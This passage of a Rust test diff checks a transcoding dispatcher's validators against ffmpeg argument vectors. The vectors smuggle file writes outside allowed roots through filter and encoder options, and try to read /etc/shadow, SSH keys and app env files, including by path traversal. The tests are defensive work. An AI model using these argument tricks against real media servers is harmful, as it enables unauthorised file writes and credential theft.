+            "/var/cache/jellyfin/transcodes/ok.mp4",
+        ];
+        assert!(!has_network_input(&local_graph));
+    }
+
+    #[test]
+    fn rereview_r3_f2_file_writing_vectors_detected_for_outside_roots_and_clamped_cwd() {
+        let jf_roots = [
+            "/var/cache/jellyfin/transcodes",
+            "/var/cache/jellyfin/af-tmp",
+        ];
+
+        // 1. Absolute outside-root variants -> caught by first_output_path_outside_roots and dispatcher_force_local_reason.
+        let outside_cases: &[(&str, &[&str])] = &[
+            (
+                "-hls_subtitle_path outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-c:s",
+                    "webvtt",
+                    "-f",
+                    "hls",
+                    "-hls_subtitle_path",
+                    "/tmp/pwn.m3u8",
+                    "-hls_segment_filename",
+                    "/var/cache/jellyfin/transcodes/s%d.ts",
+                    "/var/cache/jellyfin/transcodes/out.m3u8",
+                ],
+            ),
+            (
+                "-f fifo -fifo_format tee outside slave",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-map",
+                    "0:v",
+                    "-c:v",
+                    "libx264",
+                    "-f",
+                    "fifo",
+                    "-fifo_format",
+                    "tee",
+                    "/var/cache/jellyfin/transcodes/ok.ts|[f=mpegts]/tmp/pwn.ts",
+                ],
+            ),
+            (
+                "-f fifo -format_opts hls_segment_filename outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-map",
+                    "0:v",
+                    "-c:v",
+                    "libx264",
+                    "-f",
+                    "fifo",
+                    "-fifo_format",
+                    "hls",
+                    "-format_opts",
+                    "hls_segment_filename=/tmp/pwn_%d.ts",
+                    "/var/cache/jellyfin/transcodes/ok.m3u8",
+                ],
+            ),
+            (
+                "-vf metadata file= outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-vf",
+                    "metadata=mode=print:file=/tmp/pwn.txt",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-af ametadata file= outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-af",
+                    "ametadata=mode=print:file=/tmp/pwn_a.txt",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-vf signature filename= outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-vf",
+                    "signature=filename=/tmp/pwn.sig",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-vf psnr stats_file= outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-vf",
+                    "psnr=stats_file=/tmp/pwn.psnr",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-vf ssim stats_file= outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-vf",
+                    "ssim=stats_file=/tmp/pwn.ssim",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "generic future filter file= outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-vf",
+                    "futurefilter=mode=1:file=/tmp/pwn.log",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-x265-params stats= outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx265",
+                    "-x265-params",
+                    "pass=1:stats=/tmp/pwn.log",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-x265-params csv= outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx265",
+                    "-x265-params",
+                    "csv=/tmp/pwn.csv",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-x265-params analysis-save= outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx265",
+                    "-x265-params",
+                    "analysis-save=/tmp/pwn.dat",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-x265-params analysis-load= outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx265",
+                    "-x265-params",
+                    "analysis-load=/tmp/pwn.dat",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-x264-params stats= outside roots",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-x264-params",
+                    "pass=1:stats=/tmp/pwn264.log",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+        ];
+
+        for (label, args) in outside_cases {
+            assert!(
+                first_output_path_outside_roots(args, "/var/lib/jellyfin", &jf_roots).is_some(),
+                "first_output_path_outside_roots must catch '{label}'"
+            );
+            assert!(
+                dispatcher_force_local_reason_for_app(
+                    Some(af_models::transcode_apps::TranscodeAppId::Jellyfin),
+                    args,
+                    "/var/lib/jellyfin",
+                    &jf_roots,
+                )
+                .is_some(),
+                "dispatcher_force_local_reason_for_app must force local for '{label}'"
+            );
+        }
+
+        // 2. Relative variants -> caught by first_cwd_relative_output_path when worker clamps cwd.
+        let relative_cases: &[(&str, &[&str])] = &[
+            (
+                "relative -hls_subtitle_path",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-f",
+                    "hls",
+                    "-hls_subtitle_path",
+                    "pwn.m3u8",
+                    "/var/cache/jellyfin/transcodes/out.m3u8",
+                ],
+            ),
+            (
+                "relative -f fifo -fifo_format tee slave",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-f",
+                    "fifo",
+                    "-fifo_format",
+                    "tee",
+                    "/var/cache/jellyfin/transcodes/ok.ts|[f=mpegts]pwn.ts",
+                ],
+            ),
+            (
+                "relative -f fifo -format_opts",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-f",
+                    "fifo",
+                    "-fifo_format",
+                    "hls",
+                    "-format_opts",
+                    "hls_segment_filename=pwn_%d.ts",
+                    "/var/cache/jellyfin/transcodes/ok.m3u8",
+                ],
+            ),
+            (
+                "relative -vf metadata file=",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-vf",
+                    "metadata=mode=print:file=pwn.txt",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "relative -vf signature filename=",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-vf",
+                    "signature=filename=pwn.sig",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "relative -vf psnr stats_file=",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-vf",
+                    "psnr=stats_file=pwn.psnr",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "relative -x265-params stats=",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx265",
+                    "-x265-params",
+                    "pass=1:stats=pwn.log",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "relative -x264-params stats=",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-x264-params",
+                    "pass=1:stats=pwn264.log",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+        ];
+
+        for (label, args) in relative_cases {
+            assert!(
+                first_cwd_relative_output_path(args).is_some(),
+                "first_cwd_relative_output_path must catch '{label}'"
+            );
+        }
+
+        // 3. Read-only filters (`subtitles=filename=...`, `lut3d=file=...`) MUST NOT be flagged as outputs.
+        let readonly_subtitles = [
+            "-i",
+            "/mnt/media/x.mkv",
+            "-vf",
+            "subtitles=filename='/mnt/media/sub.srt',lut3d=file='/mnt/media/tone.cube'",
+            "-c:v",
+            "libx264",
+            "/var/cache/jellyfin/transcodes/ok.m3u8",
+        ];
+        assert_eq!(
+            first_output_path_outside_roots(&readonly_subtitles, "/", &jf_roots),
+            None,
+            "read-only subtitles/lut3d filters must not be classified as output paths"
+        );
+        assert_eq!(first_cwd_relative_output_path(&readonly_subtitles), None);
+    }
+
+    #[test]
+    fn rereview_r3_f4_f5_f6_home_top_hidden_custom_roots_and_etc_fonts() {
+        use af_models::transcode_apps::TranscodeAppId;
+
+        let empty_env: &[(&str, &str)] = &[];
+        let (jf_deny, jf_allow) = deny_zones_for_app(TranscodeAppId::Jellyfin);
+
+        // F4: Hidden entries directly under /home must be denied.
+        for hidden in [
+            "/home/.ecryptfs/alice/.Private/secret",
+            "/home/.snapshots/1/snapshot/etc/shadow",
+            "/home/.secret/id_rsa",
+            "/home/.hidden",
+        ] {
+            let args = [
+                "-i",
+                hidden,
+                "-c:v",
+                "libx264",
+                "/var/cache/jellyfin/transcodes/out.mp4",
+            ];
+            assert!(
+                first_deny_zone_violation(&args, "/", empty_env, &jf_deny, &jf_allow).is_some(),
+                "top-level hidden /home path '{hidden}' must be denied"
+            );
+            assert!(
+                validate_worker_request(&args, "/", empty_env).is_err(),
+                "worker validation must deny top-level hidden /home path '{hidden}'"
+            );
+        }
+        // Visible /home/<user>/... stays allowed.
+        let visible_home = [
+            "-i",
+            "/home/alice/Media/movie.mkv",
+            "-c:v",
+            "libx264",
+            "/var/cache/jellyfin/transcodes/out.mp4",
+        ];
+        assert_eq!(
+            first_deny_zone_violation(&visible_home, "/", empty_env, &jf_deny, &jf_allow),
+            None
+        );
+
+        // F5: Custom-root Jellyfin and Silo jobs attributed via source_app may reference their own
+        // /var/lib/<app> state dir (and cwd) without being forced local, while cross-app state
+        // dirs remain denied.
+        let custom_jf_roots = ["/mnt/nvme/jf-transcodes", "/mnt/nvme/jf-tmp"];
+        let custom_jf_args = [
+            "-i",
+            "/mnt/media/movie.mkv",
+            "-vf",
+            "subtitles=f='/var/lib/jellyfin/data/subtitles/sub.ass'",
+            "-c:v",
+            "libx264",
+            "/mnt/nvme/jf-transcodes/stream.m3u8",
+        ];
+        assert_eq!(
+            dispatcher_force_local_reason_for_app(
+                Some(TranscodeAppId::Jellyfin),
+                &custom_jf_args,
+                "/var/lib/jellyfin",
+                &custom_jf_roots,
+            ),
+            None,
+            "custom-root Jellyfin job with own /var/lib/jellyfin cwd & subtitle must not be forced local"
+        );
+        // Custom-root Jellyfin referencing Silo's /var/lib/silo is still forced local.
+        let custom_jf_cross = [
+            "-i",
+            "/mnt/media/movie.mkv",
+            "-vf",
+            "subtitles=f='/var/lib/silo/sub.ass'",
+            "-c:v",
+            "libx264",
+            "/mnt/nvme/jf-transcodes/stream.m3u8",
+        ];
+        assert!(dispatcher_force_local_reason_for_app(
+            Some(TranscodeAppId::Jellyfin),
+            &custom_jf_cross,
+            "/var/lib/jellyfin",
+            &custom_jf_roots,
+        )
+        .is_some());
+
+        let custom_silo_roots = ["/mnt/nvme/silo-transcode", "/mnt/nvme/silo-tmp"];
+        let custom_silo_args = [
+            "-i",
+            "/mnt/media/movie.mkv",
+            "-c:v",
+            "libx264",
+            "/mnt/nvme/silo-transcode/s1/stream.m3u8",
+        ];
+        assert_eq!(
+            dispatcher_force_local_reason_for_app(
+                Some(TranscodeAppId::Silo),
+                &custom_silo_args,
+                "/var/lib/silo",
+                &custom_silo_roots,
+            ),
+            None,
+            "custom-root Silo job with own /var/lib/silo cwd must not be forced local"
+        );
+        assert!(dispatcher_force_local_reason_for_app(
+            Some(TranscodeAppId::Silo),
+            &custom_silo_args,
+            "/var/lib/jellyfin",
+            &custom_silo_roots,
+        )
+        .is_some());
+
+        // F6: Read-only /etc/fonts (forwarded via FONTCONFIG_FILE / FONTCONFIG_PATH) is allowed,
+        // while /etc/passwd, /etc/fonts/../passwd, /etc/fonts2, /etc/aetherflow, etc. are denied.
+        let fontconfig_env = [
+            ("FONTCONFIG_FILE", "/etc/fonts/fonts.conf"),
+            ("FONTCONFIG_PATH", "/etc/fonts:/var/cache/jellyfin/fonts"),
+        ];
+        let basic_jf = [
+            "-i",
+            "/mnt/media/movie.mkv",
+            "-c:v",
+            "libx264",
+            "/var/cache/jellyfin/transcodes/out.mp4",
+        ];
+        assert_eq!(
+            first_deny_zone_violation(
+                &basic_jf,
+                "/var/lib/jellyfin",
+                &fontconfig_env,
+                &jf_deny,
+                &jf_allow
+            ),
+            None,
+            "FONTCONFIG_FILE=/etc/fonts/fonts.conf and FONTCONFIG_PATH=/etc/fonts must pass"
+        );
+        assert!(
+            validate_worker_request(&basic_jf, "/var/lib/jellyfin", &fontconfig_env).is_ok(),
+            "worker validation must accept forwarded /etc/fonts fontconfig env"
+        );
+
+        for denied_etc in [
+            "/etc/passwd",
+            "/etc/shadow",
+            "/etc/fonts/../passwd",
+            "/etc/fonts2/fonts.conf",
+            "/etc/aetherflow/aetherflow.env",
+            "/etc/silo/silo.env",
+        ] {
+            assert!(
+                first_deny_zone_violation(
+                    &basic_jf,
+                    "/",
+                    &[("FONTCONFIG_FILE", denied_etc)],
+                    &jf_deny,
+                    &jf_allow,
+                )
+                .is_some(),
+                "non-/etc/fonts path '{denied_etc}' must stay denied"
+            );
+            assert!(
+                validate_worker_request(&basic_jf, "/", &[("FONTCONFIG_FILE", denied_etc)])
+                    .is_err(),
+                "worker validation must deny '{denied_etc}'"
+            );
+        }
     }
 }
